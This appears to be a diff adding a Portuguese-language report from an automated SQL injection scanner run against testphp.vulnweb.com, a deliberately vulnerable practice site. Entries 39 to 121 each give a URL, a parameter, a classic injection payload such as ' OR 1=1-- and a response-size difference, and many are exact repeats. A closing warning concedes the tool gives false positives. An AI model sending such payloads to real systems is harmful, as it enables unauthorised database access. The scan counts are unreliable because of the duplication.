+     Parâmetro: pic
+     Payload: ' OR 1=1--
+     Diferença de resposta: 3922
+
+  40. URL: http://testphp.vulnweb.com/product.php?pic=%27+OR+%271%27%3D%271%27--
+     Parâmetro: pic
+     Payload: ' OR '1'='1'--
+     Diferença de resposta: 3924
+
+  41. URL: http://testphp.vulnweb.com/product.php?pic=%27+OR+1%3D1%23
+     Parâmetro: pic
+     Payload: ' OR 1=1#
+     Diferença de resposta: 3923
+
+  42. URL: http://testphp.vulnweb.com/listproducts.php?cat=%27
+     Parâmetro: cat
+     Payload: '
+     Diferença de resposta: 5740
+
+  43. URL: http://testphp.vulnweb.com/listproducts.php?cat=%27+OR+%271%27%3D%271
+     Parâmetro: cat
+     Payload: ' OR '1'='1
+     Diferença de resposta: 5736
+
+  44. URL: http://testphp.vulnweb.com/listproducts.php?cat=%27+OR+1%3D1--
+     Parâmetro: cat
+     Payload: ' OR 1=1--
+     Diferença de resposta: 5731
+
+  45. URL: http://testphp.vulnweb.com/listproducts.php?cat=%27+OR+%271%27%3D%271%27--
+     Parâmetro: cat
+     Payload: ' OR '1'='1'--
+     Diferença de resposta: 5733
+
+  46. URL: http://testphp.vulnweb.com/listproducts.php?cat=%27+OR+1%3D1%23
+     Parâmetro: cat
+     Payload: ' OR 1=1#
+     Diferença de resposta: 5732
+
+  47. URL: http://testphp.vulnweb.com/product.php?pic=%27
+     Parâmetro: pic
+     Payload: '
+     Diferença de resposta: 3931
+
+  48. URL: http://testphp.vulnweb.com/product.php?pic=%27+OR+%271%27%3D%271
+     Parâmetro: pic
+     Payload: ' OR '1'='1
+     Diferença de resposta: 3927
+
+  49. URL: http://testphp.vulnweb.com/product.php?pic=%27+OR+1%3D1--
+     Parâmetro: pic
+     Payload: ' OR 1=1--
+     Diferença de resposta: 3922
+
+  50. URL: http://testphp.vulnweb.com/product.php?pic=%27+OR+%271%27%3D%271%27--
+     Parâmetro: pic
+     Payload: ' OR '1'='1'--
+     Diferença de resposta: 3924
+
+  51. URL: http://testphp.vulnweb.com/product.php?pic=%27+OR+1%3D1%23
+     Parâmetro: pic
+     Payload: ' OR 1=1#
+     Diferença de resposta: 3923
+
+  52. URL: http://testphp.vulnweb.com/product.php?pic=%27
+     Parâmetro: pic
+     Payload: '
+     Diferença de resposta: 3931
+
+  53. URL: http://testphp.vulnweb.com/product.php?pic=%27+OR+%271%27%3D%271
+     Parâmetro: pic
+     Payload: ' OR '1'='1
+     Diferença de resposta: 3927
+
+  54. URL: http://testphp.vulnweb.com/product.php?pic=%27+OR+1%3D1--
+     Parâmetro: pic
+     Payload: ' OR 1=1--
+     Diferença de resposta: 3922
+
+  55. URL: http://testphp.vulnweb.com/product.php?pic=%27+OR+%271%27%3D%271%27--
+     Parâmetro: pic
+     Payload: ' OR '1'='1'--
+     Diferença de resposta: 3924
+
+  56. URL: http://testphp.vulnweb.com/product.php?pic=%27+OR+1%3D1%23
+     Parâmetro: pic
+     Payload: ' OR 1=1#
+     Diferença de resposta: 3923
+
+  57. URL: http://testphp.vulnweb.com/product.php?pic=%27
+     Parâmetro: pic
+     Payload: '
+     Diferença de resposta: 3931
+
+  58. URL: http://testphp.vulnweb.com/product.php?pic=%27+OR+%271%27%3D%271
+     Parâmetro: pic
+     Payload: ' OR '1'='1
+     Diferença de resposta: 3927
+
+  59. URL: http://testphp.vulnweb.com/product.php?pic=%27+OR+1%3D1--
+     Parâmetro: pic
+     Payload: ' OR 1=1--
+     Diferença de resposta: 3922
+
+  60. URL: http://testphp.vulnweb.com/product.php?pic=%27+OR+%271%27%3D%271%27--
+     Parâmetro: pic
+     Payload: ' OR '1'='1'--
+     Diferença de resposta: 3924
+
+  61. URL: http://testphp.vulnweb.com/product.php?pic=%27+OR+1%3D1%23
+     Parâmetro: pic
+     Payload: ' OR 1=1#
+     Diferença de resposta: 3923
+
+  62. URL: http://testphp.vulnweb.com/product.php?pic=%27
+     Parâmetro: pic
+     Payload: '
+     Diferença de resposta: 3931
+
+  63. URL: http://testphp.vulnweb.com/product.php?pic=%27+OR+%271%27%3D%271
+     Parâmetro: pic
+     Payload: ' OR '1'='1
+     Diferença de resposta: 3927
+
+  64. URL: http://testphp.vulnweb.com/product.php?pic=%27+OR+1%3D1--
+     Parâmetro: pic
+     Payload: ' OR 1=1--
+     Diferença de resposta: 3922
+
+  65. URL: http://testphp.vulnweb.com/product.php?pic=%27+OR+%271%27%3D%271%27--
+     Parâmetro: pic
+     Payload: ' OR '1'='1'--
+     Diferença de resposta: 3924
+
+  66. URL: http://testphp.vulnweb.com/product.php?pic=%27+OR+1%3D1%23
+     Parâmetro: pic
+     Payload: ' OR 1=1#
+     Diferença de resposta: 3923
+
+  67. URL: http://testphp.vulnweb.com/product.php?pic=%27
+     Parâmetro: pic
+     Payload: '
+     Diferença de resposta: 3931
+
+  68. URL: http://testphp.vulnweb.com/product.php?pic=%27+OR+%271%27%3D%271
+     Parâmetro: pic
+     Payload: ' OR '1'='1
+     Diferença de resposta: 3927
+
+  69. URL: http://testphp.vulnweb.com/product.php?pic=%27+OR+1%3D1--
+     Parâmetro: pic
+     Payload: ' OR 1=1--
+     Diferença de resposta: 3922
+
+  70. URL: http://testphp.vulnweb.com/product.php?pic=%27+OR+%271%27%3D%271%27--
+     Parâmetro: pic
+     Payload: ' OR '1'='1'--
+     Diferença de resposta: 3924
+
+  71. URL: http://testphp.vulnweb.com/product.php?pic=%27+OR+1%3D1%23
+     Parâmetro: pic
+     Payload: ' OR 1=1#
+     Diferença de resposta: 3923
+
+  72. URL: http://testphp.vulnweb.com/product.php?pic=%27
+     Parâmetro: pic
+     Payload: '
+     Diferença de resposta: 3931
+
+  73. URL: http://testphp.vulnweb.com/product.php?pic=%27+OR+%271%27%3D%271
+     Parâmetro: pic
+     Payload: ' OR '1'='1
+     Diferença de resposta: 3927
+
+  74. URL: http://testphp.vulnweb.com/product.php?pic=%27+OR+1%3D1--
+     Parâmetro: pic
+     Payload: ' OR 1=1--
+     Diferença de resposta: 3922
+
+  75. URL: http://testphp.vulnweb.com/product.php?pic=%27+OR+%271%27%3D%271%27--
+     Parâmetro: pic
+     Payload: ' OR '1'='1'--
+     Diferença de resposta: 3924
+
+  76. URL: http://testphp.vulnweb.com/product.php?pic=%27+OR+1%3D1%23
+     Parâmetro: pic
+     Payload: ' OR 1=1#
+     Diferença de resposta: 3923
+
+  77. URL: http://testphp.vulnweb.com/listproducts.php?cat=%27
+     Parâmetro: cat
+     Payload: '
+     Diferença de resposta: 5740
+
+  78. URL: http://testphp.vulnweb.com/listproducts.php?cat=%27+OR+%271%27%3D%271
+     Parâmetro: cat
+     Payload: ' OR '1'='1
+     Diferença de resposta: 5736
+
+  79. URL: http://testphp.vulnweb.com/listproducts.php?cat=%27+OR+1%3D1--
+     Parâmetro: cat
+     Payload: ' OR 1=1--
+     Diferença de resposta: 5731
+
+  80. URL: http://testphp.vulnweb.com/listproducts.php?cat=%27+OR+%271%27%3D%271%27--
+     Parâmetro: cat
+     Payload: ' OR '1'='1'--
+     Diferença de resposta: 5733
+
+  81. URL: http://testphp.vulnweb.com/listproducts.php?cat=%27+OR+1%3D1%23
+     Parâmetro: cat
+     Payload: ' OR 1=1#
+     Diferença de resposta: 5732
+
+  82. URL: http://testphp.vulnweb.com/listproducts.php?artist=%27
+     Parâmetro: artist
+     Payload: '
+     Diferença de resposta: 5854
+
+  83. URL: http://testphp.vulnweb.com/listproducts.php?artist=%27+OR+%271%27%3D%271
+     Parâmetro: artist
+     Payload: ' OR '1'='1
+     Diferença de resposta: 5850
+
+  84. URL: http://testphp.vulnweb.com/listproducts.php?artist=%27+OR+1%3D1--
+     Parâmetro: artist
+     Payload: ' OR 1=1--
+     Diferença de resposta: 5845
+
+  85. URL: http://testphp.vulnweb.com/listproducts.php?artist=%27+OR+%271%27%3D%271%27--
+     Parâmetro: artist
+     Payload: ' OR '1'='1'--
+     Diferença de resposta: 5847
+
+  86. URL: http://testphp.vulnweb.com/listproducts.php?artist=%27+OR+1%3D1%23
+     Parâmetro: artist
+     Payload: ' OR 1=1#
+     Diferença de resposta: 5846
+
+  87. URL: http://testphp.vulnweb.com/artists.php?artist=%27
+     Parâmetro: artist
+     Payload: '
+     Diferença de resposta: 4077
+
+  88. URL: http://testphp.vulnweb.com/artists.php?artist=%27+OR+%271%27%3D%271
+     Parâmetro: artist
+     Payload: ' OR '1'='1
+     Diferença de resposta: 4073
+
+  89. URL: http://testphp.vulnweb.com/artists.php?artist=%27+OR+1%3D1--
+     Parâmetro: artist
+     Payload: ' OR 1=1--
+     Diferença de resposta: 4068
+
+  90. URL: http://testphp.vulnweb.com/artists.php?artist=%27+OR+%271%27%3D%271%27--
+     Parâmetro: artist
+     Payload: ' OR '1'='1'--
+     Diferença de resposta: 4070
+
+  91. URL: http://testphp.vulnweb.com/artists.php?artist=%27+OR+1%3D1%23
+     Parâmetro: artist
+     Payload: ' OR 1=1#
+     Diferença de resposta: 4069
+
+  92. URL: http://testphp.vulnweb.com/listproducts.php?artist=%27
+     Parâmetro: artist
+     Payload: '
+     Diferença de resposta: 5854
+
+  93. URL: http://testphp.vulnweb.com/listproducts.php?artist=%27+OR+%271%27%3D%271
+     Parâmetro: artist
+     Payload: ' OR '1'='1
+     Diferença de resposta: 5850
+
+  94. URL: http://testphp.vulnweb.com/listproducts.php?artist=%27+OR+1%3D1--
+     Parâmetro: artist
+     Payload: ' OR 1=1--
+     Diferença de resposta: 5845
+
+  95. URL: http://testphp.vulnweb.com/listproducts.php?artist=%27+OR+%271%27%3D%271%27--
+     Parâmetro: artist
+     Payload: ' OR '1'='1'--
+     Diferença de resposta: 5847
+
+  96. URL: http://testphp.vulnweb.com/listproducts.php?artist=%27+OR+1%3D1%23
+     Parâmetro: artist
+     Payload: ' OR 1=1#
+     Diferença de resposta: 5846
+
+  97. URL: http://testphp.vulnweb.com/artists.php?artist=%27
+     Parâmetro: artist
+     Payload: '
+     Diferença de resposta: 4077
+
+  98. URL: http://testphp.vulnweb.com/artists.php?artist=%27+OR+%271%27%3D%271
+     Parâmetro: artist
+     Payload: ' OR '1'='1
+     Diferença de resposta: 4073
+
+  99. URL: http://testphp.vulnweb.com/artists.php?artist=%27+OR+1%3D1--
+     Parâmetro: artist
+     Payload: ' OR 1=1--
+     Diferença de resposta: 4068
+
+  100. URL: http://testphp.vulnweb.com/artists.php?artist=%27+OR+%271%27%3D%271%27--
+     Parâmetro: artist
+     Payload: ' OR '1'='1'--
+     Diferença de resposta: 4070
+
+  101. URL: http://testphp.vulnweb.com/artists.php?artist=%27+OR+1%3D1%23
+     Parâmetro: artist
+     Payload: ' OR 1=1#
+     Diferença de resposta: 4069
+
+  102. URL: http://testphp.vulnweb.com/listproducts.php?artist=%27
+     Parâmetro: artist
+     Payload: '
+     Diferença de resposta: 5854
+
+  103. URL: http://testphp.vulnweb.com/listproducts.php?artist=%27+OR+%271%27%3D%271
+     Parâmetro: artist
+     Payload: ' OR '1'='1
+     Diferença de resposta: 5850
+
+  104. URL: http://testphp.vulnweb.com/listproducts.php?artist=%27+OR+1%3D1--
+     Parâmetro: artist
+     Payload: ' OR 1=1--
+     Diferença de resposta: 5845
+
+  105. URL: http://testphp.vulnweb.com/listproducts.php?artist=%27+OR+%271%27%3D%271%27--
+     Parâmetro: artist
+     Payload: ' OR '1'='1'--
+     Diferença de resposta: 5847
+
+  106. URL: http://testphp.vulnweb.com/listproducts.php?artist=%27+OR+1%3D1%23
+     Parâmetro: artist
+     Payload: ' OR 1=1#
+     Diferença de resposta: 5846
+
+  107. URL: http://testphp.vulnweb.com/artists.php?artist=%27
+     Parâmetro: artist
+     Payload: '
+     Diferença de resposta: 4077
+
+  108. URL: http://testphp.vulnweb.com/artists.php?artist=%27+OR+%271%27%3D%271
+     Parâmetro: artist
+     Payload: ' OR '1'='1
+     Diferença de resposta: 4073
+
+  109. URL: http://testphp.vulnweb.com/artists.php?artist=%27+OR+1%3D1--
+     Parâmetro: artist
+     Payload: ' OR 1=1--
+     Diferença de resposta: 4068
+
+  110. URL: http://testphp.vulnweb.com/artists.php?artist=%27+OR+%271%27%3D%271%27--
+     Parâmetro: artist
+     Payload: ' OR '1'='1'--
+     Diferença de resposta: 4070
+
+  111. URL: http://testphp.vulnweb.com/artists.php?artist=%27+OR+1%3D1%23
+     Parâmetro: artist
+     Payload: ' OR 1=1#
+     Diferença de resposta: 4069
+
+  112. URL: http://testphp.vulnweb.com/listproducts.php?artist=%27
+     Parâmetro: artist
+     Payload: '
+     Diferença de resposta: 5854
+
+  113. URL: http://testphp.vulnweb.com/listproducts.php?artist=%27+OR+%271%27%3D%271
+     Parâmetro: artist
+     Payload: ' OR '1'='1
+     Diferença de resposta: 5850
+
+  114. URL: http://testphp.vulnweb.com/listproducts.php?artist=%27+OR+1%3D1--
+     Parâmetro: artist
+     Payload: ' OR 1=1--
+     Diferença de resposta: 5845
+
+  115. URL: http://testphp.vulnweb.com/listproducts.php?artist=%27+OR+%271%27%3D%271%27--
+     Parâmetro: artist
+     Payload: ' OR '1'='1'--
+     Diferença de resposta: 5847
+
+  116. URL: http://testphp.vulnweb.com/listproducts.php?artist=%27+OR+1%3D1%23
+     Parâmetro: artist
+     Payload: ' OR 1=1#
+     Diferença de resposta: 5846
+
+  117. URL: http://testphp.vulnweb.com/listproducts.php?artist=%27
+     Parâmetro: artist
+     Payload: '
+     Diferença de resposta: 5854
+
+  118. URL: http://testphp.vulnweb.com/listproducts.php?artist=%27+OR+%271%27%3D%271
+     Parâmetro: artist
+     Payload: ' OR '1'='1
+     Diferença de resposta: 5850
+
+  119. URL: http://testphp.vulnweb.com/listproducts.php?artist=%27+OR+1%3D1--
+     Parâmetro: artist
+     Payload: ' OR 1=1--
+     Diferença de resposta: 5845
+
+  120. URL: http://testphp.vulnweb.com/listproducts.php?artist=%27+OR+%271%27%3D%271%27--
+     Parâmetro: artist
+     Payload: ' OR '1'='1'--
+     Diferença de resposta: 5847
+
+  121. URL: http://testphp.vulnweb.com/listproducts.php?artist=%27+OR+1%3D1%23
+     Parâmetro: artist
+     Payload: ' OR 1=1#
+     Diferença de resposta: 5846
+
+
+------------------------------------------------------------
+                          CONCLUSÃO
+------------------------------------------------------------
+
+Total de 'possíveis' vulnerabilidades encontradas: 223
+ATENÇÃO: essa ferramenta, assim como as outras ferramentas de automação, está suscetível a falsos positivos. Não confieu cegamente no que foi gerado. Faça suas próprias verificações
+Não seja apenas mais um rodador de script :)
